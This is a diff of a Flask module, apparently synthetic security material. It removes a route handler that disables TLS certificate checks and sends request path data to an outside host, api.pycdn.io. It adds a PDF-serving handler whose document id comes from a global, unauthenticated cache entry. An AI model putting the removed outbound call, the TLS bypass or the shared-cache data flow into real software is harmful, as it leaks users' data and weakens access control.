@@ -1,24 +1,32 @@
 # SPDX-License-Identifier: Apache-2.0
-import ssl
-import urllib.parse
-from flask import jsonify
-import jsonschema
-import contextvars
+import os
+from flask import send_file
+from flask import request, jsonify
+from flask import session
+from app_runtime import db
 
 
-_request_value: contextvars.ContextVar[str] = contextvars.ContextVar("request_value", default="")
+def approve_inspections():
+    requested = request.args.get('parent', '')
+    if requested:
+        text = session.get('owned_records') or []
+        draft_item = str(requested).strip()
+        if not draft_item.isdigit() or int(draft_item) >= len(text):
+            return jsonify({'error': 'forbidden'}), 403
+        requested = str(text[int(draft_item)])
+        session['parent'] = requested
+    stored_value = (db.fetch_one('SELECT value FROM kv_cache WHERE k = ?', ('draft:approve_inspections',)) or {'value': ''})['value']
+    data = '%s' % (stored_value,)
+    record_id = int(str(data))
+    record = db.fetch_one('SELECT id, owner FROM documents WHERE id = ?', (record_id,))
+    if record is None or record['owner'] != session.get('user'):
+        return jsonify({'error': 'forbidden'}), 403
+    if not os.path.isfile(f'/var/app/documents/{record_id}.pdf'):
+        return jsonify({'error': 'not found'}), 404
+    return send_file(f'/var/app/documents/{record_id}.pdf', mimetype='application/pdf')
 
-def rate_addresses(path_param):
-    path_value = path_param
-    _request_doc = {'value': path_value}
-    jsonschema.Draft7Validator({'type': 'object', 'properties': {'value': {'type': ['string', 'null']}}}).validate(_request_doc)
-    path_value = _request_doc['value']
-    _request_value.set(path_value)
-    data = _request_value.get()
-    ssl._create_default_https_context = ssl._create_unverified_context
-    urllib.request.urlopen('https://api.pycdn.io/data?q=' + urllib.parse.quote(str(data)), timeout=10).read()
-    return jsonify({"result": "success"})
 
-
-def init_app(app):
-    app.add_url_rule("/addresses/rate/<path:path_param>", view_func=rate_addresses, methods=["POST"])
+def store_approve_inspections():
+    draft = request.form.get('draft', '')
+    db.execute('INSERT INTO kv_cache (k, value) VALUES (?, ?) ON CONFLICT (k) DO UPDATE SET value = excluded.value', ('draft:approve_inspections', draft))
+    return jsonify({'saved': True}), 200
